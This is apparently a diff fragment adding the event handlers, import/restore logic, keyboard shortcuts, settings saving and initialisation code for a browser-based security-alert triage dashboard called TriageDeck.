+  document.addEventListener('input', e => {
+    if (e.target.id === 'f-q') { app.ui.q = e.target.value; renderQueue(); }
+    if (e.target.id === 'shift-note') {
+      app.state.settings.shiftNote = e.target.value;
+      const pre = $('#brief-text');
+      const md = buildBrief(alerts(), app.state.settings, { now: now(), sourceLabel: app.state.source ? app.state.source.label : '' });
+      pre.textContent = md + (e.target.value ? `\n\n## Analyst note\n\n${e.target.value}` : '');
+      persist();
+    }
+    if (e.target.id === 'import-text') {
+      clearTimeout(window._impTimer);
+      window._impTimer = setTimeout(() => {
+        const v = e.target.value.trim();
+        if (v.length > 20) previewImport(v, 'Pasted export');
+      }, 400);
+    }
+  });
+
+  document.addEventListener('change', e => {
+    if (e.target.id === 'f-status') { app.ui.status = e.target.value; renderQueue(); }
+    if (e.target.id === 'f-tactic') { app.ui.tactic = e.target.value; renderQueue(); }
+    if (e.target.id === 'f-sort') { app.ui.sort = e.target.value; renderQueue(); }
+    if (e.target.id === 'f-breached') { app.ui.breached = e.target.checked; renderQueue(); }
+    if (e.target.id === 'tech-override' && app.ui.selectedId) {
+      const a = alerts().find(x => x.id === app.ui.selectedId);
+      a.techniqueOverride = e.target.value || null;
+      a.techniqueId = e.target.value || null;
+      if (!e.target.value) a.techniqueId = null;
+      a.techniqueAuto = false;
+      rescoreAll(alerts(), app.state.settings, now());
+      persist();
+      renderAll();
+      toast('Technique mapping updated and risk recomputed.', 'ok');
+    }
+    if (e.target.id === 'import-file') {
+      const f = e.target.files[0];
+      if (!f) return;
+      const reader = new FileReader();
+      reader.onload = () => previewImport(String(reader.result), f.name);
+      reader.readAsText(f);
+    }
+    if (e.target.id === 'state-file') {
+      const f = e.target.files[0];
+      if (!f) return;
+      const reader = new FileReader();
+      reader.onload = () => {
+        try {
+          const s = JSON.parse(String(reader.result));
+          if (!Array.isArray(s.alerts)) throw new Error('No alerts in that workspace file');
+          app.state = { ...app.state, ...s };
+          rescoreAll(alerts(), app.state.settings, now());
+          persist(); renderAll();
+          toast('Workspace restored.', 'ok');
+        } catch (err) { toast('Could not read that file: ' + err.message, 'warn'); }
+      };
+      reader.readAsText(f);
+    }
+    if (e.target.dataset && e.target.dataset.map) {
+      // remap is handled at import time; store the chosen header
+      if (!app.pendingImport) return;
+      app.pendingImport.mapping = app.pendingImport.mapping || {};
+      app.pendingImport.mapping[e.target.dataset.map] = e.target.value || undefined;
+      const res = parseAny(app.pendingImport.text, { now: now(), mapping: { ...app.pendingImport.mapping } });
+      $('#import-run').textContent = `Import ${res.alerts.length} alerts`;
+      app.pendingImport.parsed = res;
+    }
+  });
+
+  $('#import-run').addEventListener('click', () => {
+    if (!app.pendingImport) return;
+    const p = app.pendingImport;
+    try {
+      if (p.parsed) {
+        app.state.alerts = p.parsed.alerts;
+        app.state.source = { type: 'import', label: p.label || 'Imported export', importedAt: now(), meta: p.parsed.meta };
+        rescoreAll(alerts(), app.state.settings, now());
+        persist(); renderAll(); closeImport();
+        toast(`Imported ${p.parsed.alerts.length} alerts.`, 'ok');
+      } else {
+        applyImport(p.text, p.label);
+        closeImport();
+      }
+    } catch (err) {
+      toast('Import failed: ' + err.message, 'warn');
+    }
+  });
+
+  $('#import-cancel').addEventListener('click', closeImport);
+  $('#import-close').addEventListener('click', closeImport);
+  $('#modal-import').addEventListener('click', e => { if (e.target.id === 'modal-import') closeImport(); });
+
+  $('#btn-import').addEventListener('click', openImport);
+  $('#btn-demo').addEventListener('click', loadDemo);
+
+  // Drag and drop anywhere
+  window.addEventListener('dragover', e => { e.preventDefault(); document.body.classList.add('dragging'); });
+  window.addEventListener('dragleave', e => { if (e.relatedTarget === null) document.body.classList.remove('dragging'); });
+  window.addEventListener('drop', e => {
+    e.preventDefault();
+    document.body.classList.remove('dragging');
+    const f = e.dataTransfer.files && e.dataTransfer.files[0];
+    if (!f) return;
+    const reader = new FileReader();
+    reader.onload = () => { openImport(); previewImport(String(reader.result), f.name); };
+    reader.readAsText(f);
+  });
+
+  // Keyboard
+  document.addEventListener('keydown', e => {
+    const typing = /input|textarea|select/i.test(document.activeElement.tagName);
+    if (e.key === 'Escape') { if (!$('#modal-import').hidden) closeImport(); else closeDrawer(); return; }
+    if (typing) return;
+    if (e.key === '/') { e.preventDefault(); $('#f-q').focus(); return; }
+    const list = queueList();
+    if (!list.length) return;
+    const idx = list.findIndex(a => a.id === app.ui.selectedId);
+    if (e.key === 'j' || e.key === 'ArrowDown') {
+      e.preventDefault();
+      openDrawer(list[Math.min(list.length - 1, idx + 1)].id);
+    } else if (e.key === 'k' || e.key === 'ArrowUp') {
+      e.preventDefault();
+      openDrawer(list[Math.max(0, idx - 1)].id);
+    } else if (e.key === 'e' && app.ui.selectedId) setStatus(app.ui.selectedId, 'escalated');
+    else if (e.key === 'c' && app.ui.selectedId) setStatus(app.ui.selectedId, 'closed-tp');
+    else if (e.key === 'x' && app.ui.selectedId) setStatus(app.ui.selectedId, 'closed-fp');
+  });
+}
+
+function demoAsAlerts() {
+  const t = now();
+  return DEMO_ALERTS.map((r, i) => ({
+    id: 'demo-' + (i + 1), ts: t - r.min * 60000, rule: r.rule, severity: r.severity,
+    srcIp: r.src, dstIp: r.dst, user: r.user, host: r.host, process: r.process,
+    description: r.description, count: r.count, logsource: r.logsource
+  }));
+}
+
+function saveSettings() {
+  const s = app.state.settings;
+  s.analyst = $('#set-analyst').value.trim();
+  s.org = $('#set-org').value.trim() || 'SOC';
+  s.shiftStart = $('#set-shift-start').value.trim() || '06:00';
+  s.shiftEnd = $('#set-shift-end').value.trim() || '14:00';
+  for (const b of BANDS) {
+    const v = parseInt($('#set-sla-' + b).value, 10);
+    if (!isNaN(v) && v > 0) s.sla[b] = v;
+  }
+  s.crownJewels = $('#set-crown').value.split(/\n/).map(x => x.trim()).filter(Boolean);
+  s.knownBad = $('#set-bad').value.split(/\n/).map(x => x.trim()).filter(Boolean);
+  rescoreAll(alerts(), s, now());
+  persist();
+  renderAll();
+  toast('Settings saved. Risk scores recomputed.', 'ok');
+}
+
+function init() {
+  bind();
+  if (!app.state.alerts.length) {
+    loadDemo();
+  } else {
+    rescoreAll(alerts(), app.state.settings, now());
+    renderAll();
+  }
+  const params = new URLSearchParams(location.hash.replace(/^#/, ''));
+  setTab(params.get('tab') || 'queue');
+  if (params.get('alert')) openDrawer(params.get('alert'));
+  // Refresh relative ages every minute so SLA state stays honest.
+  setInterval(() => {
+    if (app.ui.tab === 'queue') { renderQueue(); renderHeader(); }
+  }, 60000);
+}
+
+init();
+
+// Expose a tiny surface for console use and for automated checks.
+window.TriageDeck = {
+  state: app.state,
+  reload: renderAll,
+  importText: applyImport,
+  demo: loadDemo
+};
+
+</script>
+</body>
+</html>
